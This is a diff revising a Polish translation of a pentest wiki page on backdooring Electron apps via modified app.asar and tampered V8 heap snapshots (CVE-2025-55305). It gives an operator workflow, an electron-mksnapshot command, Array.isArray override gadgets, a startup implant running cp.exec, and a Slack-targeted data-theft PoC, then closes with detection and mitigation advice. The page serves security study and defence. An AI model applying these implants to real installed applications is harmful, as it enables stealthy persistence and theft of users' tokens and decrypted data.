@@ -1,27 +1,27 @@
-# Lokalne wstrzykiwanie kodu w Electron i manipulowanie snapshotem
+# <span class="translation-source-anchor" id="electron-local-code-injection-and-snapshot-tampering"></span>Wstrzykiwanie lokalnego kodu i manipulowanie migawkami w Electronie
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Lokalne wstrzykiwanie kodu w Electron
+## <span class="translation-source-anchor" id="electron-local-code-injection"></span>Lokalne wstrzykiwanie kodu w Electronie
 
-Jeśli możesz modyfikować lokalnie zainstalowaną aplikację Electron lub instrumentować ją, możesz sprawić, że będzie wykonywać dowolny JavaScript. Zobacz:
+Jeśli możesz modyfikować lokalnie zainstalowaną aplikację Electron lub instrumentować jej działanie, możesz być w stanie sprawić, by wykonywała dowolny kod JavaScript. Zobacz:
 
 
 {{#ref}}
 ../../macos-hardening/macos-security-and-privilege-escalation/macos-proces-abuse/macos-electron-applications-injection.md
 {{#endref}}
 
-Informacje o lokalnym inspektorze Node lub powierzchni debugowania Chromium DevTools znajdziesz w [nadużywaniu debuggera Node inspector/CEF](../../linux-hardening/software-information/electron-cef-chromium-debugger-abuse.md).
+Informacje o lokalnym inspektorze Node lub interfejsie debugowania Chromium DevTools znajdziesz w sekcji [Nadużywanie debugowania inspektora Node/CEF](../../linux-hardening/software-information/electron-cef-chromium-debugger-abuse.md).
 
-## Post-exploitation: implanty ASAR/głównego procesu
+## <span class="translation-source-anchor" id="post-exploitation-asarmain-process-implants"></span>Implanty w pliku ASAR/procesie głównym po uzyskaniu dostępu
 
-Jeśli uzyskasz **dostęp do zapisu** w katalogu zasobów aplikacji Electron, bardzo praktyczną metodą post-exploitation jest **zmodyfikowanie `app.asar`** (lub ładowanego przez niego punktu wejścia JS) i zaczekanie, aż użytkownik ponownie uruchomi aplikację. W przeciwieństwie do XSS ograniczonego do renderera, kod ładowany z **głównego procesu** jest wykonywany w **środowisku uruchomieniowym Node.js** aplikacji, więc zazwyczaj może uzyskiwać dostęp do **systemu plików**, uruchamiać polecenia, przechwytywać wywołania API Electron i sprawdzać uwierzytelniony stan aplikacji.<sup>[[1]](#references)[[7]](#references)[[8]](#references)</sup>
+Jeśli uzyskasz **dostęp do zapisu** do katalogu zasobów aplikacji Electron, bardzo praktyczną metodą działania po uzyskaniu dostępu jest **zmodyfikowanie `app.asar`** (lub ładowanego przez niego punktu wejścia JS) i poczekanie, aż użytkownik ponownie uruchomi aplikację. W przeciwieństwie do XSS ograniczonego do procesu renderera kod ładowany z **procesu głównego** jest wykonywany w **środowisku wykonawczym Node.js** aplikacji, dzięki czemu zazwyczaj może uzyskać dostęp do **systemu plików**, uruchamiać polecenia, przechwytywać wywołania API Electron oraz sprawdzać stan uwierzytelnionej aplikacji.<sup>[[1]](#references)[[7]](#references)[[8]](#references)</sup>
 
 Typowy przebieg:
 
-1. Rozpakuj `app.asar` i znajdź właściwy plik startowy na podstawie `package.json` (`main`) lub istniejącej logiki uruchamiania.
-2. Dodaj niewielki loader w **głównym procesie** (lub hook preload/głównego procesu) i ponownie spakuj archiwum.
-3. Zaczekaj, aż aplikacja zostanie ponownie uruchomiona, a następnie użyj implantu do przechwycenia danych w czasie działania, gdy użytkownik odblokuje aplikację desktopową lub się w niej uwierzytelni.
+1. Rozpakuj `app.asar` i ustal właściwy plik startowy na podstawie `package.json` (`main`) lub istniejącej logiki uruchamiania.
+2. Dodaj niewielki loader w **procesie głównym** (lub hook preload/procesu głównego) i ponownie spakuj archiwum.
+3. Poczekaj, aż aplikacja zostanie ponownie uruchomiona, a następnie użyj implantu do przechwycenia danych z jej środowiska wykonawczego po odblokowaniu aplikacji desktopowej przez użytkownika lub jego uwierzytelnieniu.
 
 Przykład minimalnej modyfikacji kodu startowego:
 
@@ -40,32 +40,31 @@ cp.exec("id")
 
 Praktyczne konsekwencje:
 
-- **Kradzież danych z zaufanego klienta**: gdy aplikacja desktopowa odszyfruje lub załaduje dane użytkownika, implant może odczytać je z runtime’u. Dlatego **klienci komunikatorów E2EE** (Signal/Slack/Mattermost) oraz **menedżery sejfów i sekretów** nadal są interesującymi celami na warstwie endpointu.
-- **Nadużycie sesji/tokenów**: implanty Electron mogą kraść cookies aplikacji, bearer tokens, nagłówki żądań, pliki workspace lub dane logowania do repozytoriów udostępnione uruchomionemu klientowi (na przykład przez uwierzytelnione rozszerzenia VS Code lub integracje Git).
-- **Pivoting z kontekstu ofiary**: zmodyfikowana aplikacja może przekazywać żądania przez stację roboczą ofiary, używając jej adresu IP, fingerprintu TLS i sesji aplikacji, zamiast jedynie eksfiltrować surowe tokeny.
+- **Kradzież danych z zaufanego klienta**: gdy aplikacja desktopowa odszyfruje lub wczyta dane użytkownika, implant może odczytać je ze środowiska wykonawczego. Dlatego **klienci komunikatorów z E2EE** (Signal/Slack/Mattermost) oraz **menedżery sejfów i sekretów** nadal są atrakcyjnymi celami na poziomie punktu końcowego.
+- **Nadużywanie sesji/tokenów**: implanty Electron mogą wykraść pliki cookie aplikacji, tokeny typu bearer, nagłówki żądań, pliki obszaru roboczego lub dane uwierzytelniające repozytoriów udostępnione działającemu klientowi (na przykład uwierzytelnione rozszerzenia VS Code lub integracje z Git).
+- **Wykorzystanie kontekstu ofiary**: zmodyfikowana aplikacja może pośredniczyć w żądaniach za pośrednictwem stacji roboczej ofiary, korzystając z jej adresu IP, odcisku TLS i sesji aplikacji, zamiast ograniczać się do eksfiltracji surowych tokenów.
 
 > [!NOTE]
-> Jeśli cel ma włączone **ASAR integrity** / **OnlyLoadAppFromAsar** lub wzmocnione **fuses** Electron, może być potrzebny inny lokalny prymityw ładowania kodu (na przykład nadużycie fuse lub snapshot tampering). Więcej lokalnych opcji implantacji i szczegółów dotyczących fuse znajdziesz na stronie poświęconej wstrzykiwaniu kodu w macOS.
+> Jeśli cel ma włączone **sprawdzanie integralności ASAR** / **OnlyLoadAppFromAsar** lub wzmocnione **bezpieczniki** Electron, może być potrzebna inna lokalna metoda ładowania kodu (na przykład nadużycie bezpieczników lub manipulowanie migawką). Więcej lokalnych opcji implantacji i szczegółów dotyczących bezpieczników opisano na stronie poświęconej wstrzykiwaniu kodu w systemie macOS.
 
-## Lokalne backdooring przez V8 heap snapshot tampering (Electron/Chromium) – CVE-2025-55305
+## <span class="translation-source-anchor" id="local-backdooring-via-v8-heap-snapshot-tampering-electronchromium--cve-2025-55305"></span>Lokalne umieszczanie backdoora przez manipulowanie migawką sterty V8 (Electron/Chromium) – CVE-2025-55305
 
-Aplikacje oparte na Electron i Chromium deserializują podczas uruchamiania gotowy snapshot sterty V8 (v8_context_snapshot.bin oraz opcjonalnie browser_v8_context_snapshot.bin), aby zainicjować każdy izolat V8 (main, preload, renderer). Historycznie fuses integralności Electron nie traktowały tych snapshotów jako wykonywalnej zawartości, przez co omijały zarówno wymuszanie integralności oparte na fuse, jak i kontrole podpisywania kodu przez system operacyjny. W rezultacie podmiana snapshotu w katalogu instalacyjnym z prawem zapisu dla użytkownika umożliwiała dyskretne, trwałe wykonanie kodu wewnątrz aplikacji bez modyfikowania podpisanych plików binarnych ani ASAR.<sup>[[2]](#references)</sup>
+Aplikacje oparte na Electronie i Chromium podczas uruchamiania deserializują wstępnie zbudowaną migawkę sterty V8 (`v8_context_snapshot.bin`, a opcjonalnie także `browser_v8_context_snapshot.bin`) w celu zainicjowania każdego izolatu V8 (procesu głównego, preload i renderera). Historycznie bezpieczniki integralności Electron nie traktowały tych migawek jako wykonywalnej zawartości, dlatego nie obejmowały ich ani mechanizmy integralności oparte na bezpiecznikach, ani kontrole podpisu kodu systemu operacyjnego. W rezultacie zastąpienie migawki w instalacji z możliwością zapisu przez użytkownika pozwalało na ukryte i trwałe wykonywanie kodu w aplikacji bez modyfikowania podpisanych plików binarnych ani archiwum ASAR.<sup>[[2]](#references)</sup>
 
-Najważniejsze informacje
-- Luka w integralności: EnableEmbeddedAsarIntegrityValidation i OnlyLoadAppFromAsar weryfikują JavaScript aplikacji wewnątrz ASAR, ale nie obejmowały snapshotów sterty V8 (CVE-2025-55305). Chromium również nie weryfikuje integralności snapshotów.<sup>[[3]](#references)[[4]](#references)</sup>
-- Warunki wstępne ataku: lokalny zapis pliku w katalogu instalacyjnym aplikacji. Jest to częste w systemach, w których aplikacje Electron lub przeglądarki Chromium są instalowane w lokalizacjach z prawem zapisu dla użytkownika (np. %AppData%\Local w Windows; /Applications, z pewnymi zastrzeżeniami, w macOS).
-- Skutek: niezawodne wykonanie JavaScriptu atakującego w dowolnym izolacie przez podmianę często używanego wbudowanego elementu („gadget”), umożliwiające trwałość i uniknięcie weryfikacji podpisu kodu.
-- Obszar podatny na atak: aplikacje Electron (nawet z włączonymi fuse) oraz przeglądarki oparte na Chromium, które ładują snapshoty z lokalizacji z prawem zapisu dla użytkownika.
+### <span class="translation-source-anchor" id="key-points"></span>Najważniejsze informacje
 
-Generowanie złośliwego snapshotu bez budowania Chromium
-- Użyj gotowego electron/mksnapshot, aby skompilować payload JS do snapshotu i nadpisać nim plik v8_context_snapshot.bin aplikacji.<sup>[[5]](#references)[[6]](#references)</sup>
+- Luka w kontroli integralności: `EnableEmbeddedAsarIntegrityValidation` i `OnlyLoadAppFromAsar` sprawdzają JavaScript aplikacji wewnątrz archiwum ASAR, ale nie obejmowały migawek sterty V8 (CVE-2025-55305). Chromium również nie sprawdza integralności migawek.<sup>[[3]](#references)[[4]](#references)</sup>
+- Warunki wstępne ataku: możliwość zapisu plików w katalogu instalacyjnym aplikacji. Jest to częste w systemach, w których aplikacje Electron lub przeglądarki Chromium są instalowane w ścieżkach zapisywalnych przez użytkownika (np. %AppData%\Local w systemie Windows; /Applications, z pewnymi zastrzeżeniami, w systemie macOS).
+- Skutek: niezawodne wykonanie kodu JavaScript atakującego w dowolnym izolacie przez podmianę często używanej funkcji wbudowanej („gadżetu”), co umożliwia utrzymanie dostępu i uniknięcie weryfikacji podpisu kodu.
+- Podatne środowiska: aplikacje Electron (nawet z włączonymi bezpiecznikami) oraz przeglądarki oparte na Chromium, które wczytują migawki z lokalizacji zapisywalnych przez użytkownika.
 
-Przykładowy minimalny payload (potwierdzenie wykonania przez wymuszenie awarii)
+### <span class="translation-source-anchor" id="generating-a-malicious-snapshot-without-building-chromium"></span>Generowanie złośliwej migawki bez kompilowania Chromium
+
+- Użyj gotowego pakietu `electron-mksnapshot`, aby skompilować ładunek JS do migawki i zastąpić plik `v8_context_snapshot.bin` aplikacji.<sup>[[5]](#references)[[6]](#references)</sup>
+
+Minimalny ładunek, który zgłasza wyjątek przy wywołaniu `Array.isArray`:
+
 ```js
-// Build snapshot from this payload
-// npx -y electron-mksnapshot@37.2.6 "/abs/path/to/payload.js"
-// Replace the application’s v8_context_snapshot.bin with the generated file
-
 const orig = Array.isArray;
 
 // Use Array.isArray as a ubiquitous gadget
@@ -75,11 +74,13 @@ Array.isArray = function () {
 };
 ```
 
-Routing payloadu uwzględniające isolate (uruchamianie różnego kodu w procesie głównym i rendererze)
-- Wykrywanie procesu głównego: globalne obiekty dostępne tylko w Node.js, takie jak process.pid, process.binding() lub process.dlopen, są dostępne w isolate procesu głównego.
-- Wykrywanie przeglądarki/renderera: globalne obiekty dostępne tylko w przeglądarce, takie jak alert, są dostępne w kontekście dokumentu.
+### <span class="translation-source-anchor" id="isolate-aware-payload-routing-run-different-code-in-main-vs-renderer"></span>Kierowanie ładunku z uwzględnieniem izolatu (uruchamianie różnego kodu w procesie głównym i rendererze)
 
-Przykładowy gadżet, który jednorazowo sprawdza możliwości Node.js w procesie głównym
+- Wykrywanie procesu głównego: w izolacie procesu głównego dostępne są globalne obiekty charakterystyczne dla Node.js, takie jak `process.pid`, `process.binding()` lub `process.dlopen`.
+- Wykrywanie przeglądarki/renderera: w kontekście dokumentu dostępne są globalne obiekty charakterystyczne dla przeglądarki, takie jak `alert`.
+
+#### <span class="translation-source-anchor" id="example-gadget-that-probes-main-process-node-capabilities-once"></span>Przykładowy gadżet, który jednokrotnie sprawdza możliwości Node.js w procesie głównym
+
 ```js
 const orig = Array.isArray;
 
@@ -109,7 +110,8 @@ Array.isArray = function() {
 };
 ```
 
-PoC kradzieży danych z kontekstu renderera/przeglądarki (np. Slack)
+#### <span class="translation-source-anchor" id="rendererbrowser-context-data-theft-poc-eg-slack"></span>PoC kradzieży danych z kontekstu renderera/przeglądarki (np. Slack)
+
 ```js
 const orig = Array.isArray;
 Array.isArray = function() {
@@ -134,36 +136,39 @@ Array.isArray = function() {
 };
 ```
 
-Workflow operatora
-1) Napisz payload.js, który nadpisuje często używany builtin (np. Array.isArray) i opcjonalnie rozgałęzia działanie zależnie od isolate.
-2) Zbuduj snapshot bez źródeł Chromium:
-   - npx -y electron-mksnapshot@37.2.6 "/abs/path/to/payload.js"
-3) Zastąp plik(i) snapshotu docelowej aplikacji:
-   - v8_context_snapshot.bin (zawsze używany)
-   - browser_v8_context_snapshot.bin (jeśli używany jest fuse LoadBrowserProcessSpecificV8Snapshot)
-4) Uruchom aplikację; gadget wykonuje się za każdym razem, gdy użyty zostanie wybrany builtin.
+### <span class="translation-source-anchor" id="operator-workflow"></span>Przebieg działania operatora
 
-Uwagi i kwestie do rozważenia
-- Ominięcie kontroli integralności/podpisu: pliki snapshotu nie są traktowane przez mechanizmy sprawdzania podpisów kodu jako natywne pliki wykonywalne i (historycznie) nie były objęte fuse Electron ani kontrolami integralności Chromium.
-- Trwałość: zastąpienie snapshotu w instalacji z prawem zapisu dla użytkownika zwykle przetrwa ponowne uruchomienie aplikacji, która nadal będzie wyglądać na podpisaną i legalną.
-- Przeglądarki Chromium: ta sama koncepcja manipulacji dotyczy Chrome i jego pochodnych zainstalowanych w lokalizacjach z prawem zapisu dla użytkownika. Chrome ma inne mechanizmy ograniczające naruszenia integralności, ale jawnie wyklucza fizyczne ataki lokalne ze swojego modelu zagrożeń.<sup>[[9]](#references)[[10]](#references)</sup>
+1) Utwórz plik `payload.js`, który podmienia często używaną funkcję wbudowaną (np. `Array.isArray`) i opcjonalnie rozgałęzia działanie w zależności od izolatu.
+2) Skompiluj migawkę bez używania źródeł Chromium, korzystając z głównej wersji `electron-mksnapshot` zgodnej z główną wersją docelowego Electron:<sup>[[6]](#references)</sup>
+   - `npx -y electron-mksnapshot@37.2.6 "/abs/path/to/payload.js"`
+3) Zastąp plik(i) migawki aplikacji docelowej, uwzględniając ustawienie bezpiecznika:<sup>[[3]](#references)</sup>
+   - `v8_context_snapshot.bin` (używany w procesach innych niż główny oraz w procesie głównym, chyba że włączono bezpiecznik oddzielnej migawki przeglądarki)
+   - `browser_v8_context_snapshot.bin` (używany w procesie głównym, gdy włączono `LoadBrowserProcessSpecificV8Snapshot`)
+4) Uruchom aplikację; gadżet wykona się za każdym razem, gdy zostanie użyta wybrana funkcja wbudowana.
 
-Wykrywanie i ograniczanie ryzyka
-- Traktuj snapshoty jako zawartość wykonywalną i uwzględniaj je w mechanizmach kontroli integralności (poprawka CVE-2025-55305).
-- Preferuj lokalizacje instalacji z prawem zapisu wyłącznie dla administratora; ustal wartości bazowe i monitoruj skróty plików v8_context_snapshot.bin oraz browser_v8_context_snapshot.bin.
-- Wykrywaj nadpisywanie builtinów we wczesnym środowisku wykonawczym oraz nieoczekiwane zmiany snapshotów; generuj alerty, gdy deserializowane snapshoty nie odpowiadają oczekiwanym wartościom.
+### <span class="translation-source-anchor" id="notes-and-considerations"></span>Uwagi i kwestie do rozważenia
+
+- Obejście kontroli integralności/podpisu: pliki migawek nie są traktowane jako natywne pliki wykonywalne przez mechanizmy weryfikacji podpisu kodu i (historycznie) nie były objęte bezpiecznikami Electron ani mechanizmami kontroli integralności Chromium.
+- Utrzymanie dostępu: zastąpienie migawki w instalacji zapisywalnej przez użytkownika zwykle przetrwa ponowne uruchomienie aplikacji i sprawia wrażenie, że aplikacja jest podpisana i legalna.
+- Przeglądarki Chromium: ta sama metoda manipulacji dotyczy Chrome i jego pochodnych zainstalowanych w lokalizacjach zapisywalnych przez użytkownika. Chrome ma inne zabezpieczenia integralności, ale jawnie wyklucza ataki wymagające fizycznego dostępu lokalnego ze swojego modelu zagrożeń.<sup>[[9]](#references)[[10]](#references)</sup>
+
+### <span class="translation-source-anchor" id="detection-and-mitigations"></span>Wykrywanie i ograniczanie ryzyka
+
+- Traktuj migawki jako zawartość wykonywalną i uwzględniaj je w egzekwowaniu integralności (poprawka CVE-2025-55305).
+- Preferuj lokalizacje instalacji zapisywalne wyłącznie przez administratora; ustal wartości bazowe i monitoruj skróty dla `v8_context_snapshot.bin` oraz `browser_v8_context_snapshot.bin`.
+- Wykrywaj zmiany wbudowanych funkcji na wczesnym etapie uruchamiania oraz nieoczekiwane zmiany migawek; generuj alerty, gdy zdeserializowane migawki nie odpowiadają oczekiwanym wartościom.
 
 ## <span class="translation-source-anchor" id="references"></span>Źródła
 
-- [1] [JS-Tap v3: post-exploitation punktów końcowych za pomocą implantów JavaScript](https://trustedsec.com/blog/js-tap-v3-endpoint-post-exploitation-with-javascript-implants)
-- [2] [Podważanie kontroli integralności kodu w celu lokalnego umieszczenia backdoora w Signal, 1Password, Slack i innych aplikacjach](https://blog.trailofbits.com/2025/09/03/subverting-code-integrity-checks-to-locally-backdoor-signal-1password-slack-and-more/)
-- [3] [Fuse Electron](https://www.electronjs.org/docs/latest/tutorial/fuses)
+- [1] [JS-Tap v3: wykorzystanie JavaScriptowych implantów po przejęciu punktu końcowego](https://trustedsec.com/blog/js-tap-v3-endpoint-post-exploitation-with-javascript-implants)
+- [2] [Obejście kontroli integralności kodu w celu lokalnego zainstalowania backdoorów w Signal, 1Password, Slacku i innych aplikacjach](https://blog.trailofbits.com/2025/09/03/subverting-code-integrity-checks-to-locally-backdoor-signal-1password-slack-and-more/)
+- [3] [Bezpieczniki Electron](https://www.electronjs.org/docs/latest/tutorial/fuses)
 - [4] [Integralność ASAR w Electron](https://www.electronjs.org/docs/latest/tutorial/asar-integrity)
-- [5] [Niestandardowe snapshoty startowe V8](https://v8.dev/blog/custom-startup-snapshots)
+- [5] [Niestandardowe migawki startowe V8](https://v8.dev/blog/custom-startup-snapshots)
 - [6] [electron/mksnapshot](https://github.com/electron/mksnapshot)
 - [7] [MITRE ATT&CK T1218.015](https://attack.mitre.org/techniques/T1218/015/)
 - [8] [Loki C2](https://github.com/boku7/Loki/)
-- [9] [Chromium: wyłączanie ładowania niepodpisanego kodu (CIG)](https://chromium.googlesource.com/chromium/src/+/refs/heads/lkgr/docs/design/sandbox.md#disable-loading-of-unsigned-code-cig)
-- [10] [FAQ dotyczące bezpieczeństwa Chrome: fizyczne ataki lokalne poza zakresem](https://chromium.googlesource.com/chromium/src/+/HEAD/docs/security/faq.md#why-arent-physically_local-attacks-in-chromes-threat-model)
+- [9] [Chromium: wyłącz ładowanie niepodpisanego kodu (CIG)](https://chromium.googlesource.com/chromium/src/+/refs/heads/lkgr/docs/design/sandbox.md#disable-loading-of-unsigned-code-cig)
+- [10] [FAQ dotyczące bezpieczeństwa Chrome: ataki wymagające fizycznego dostępu do urządzenia są poza zakresem](https://chromium.googlesource.com/chromium/src/+/HEAD/docs/security/faq.md#why-arent-physically_local-attacks-in-chromes-threat-model)
 
 {{#include ../../banners/hacktricks-training.md}}
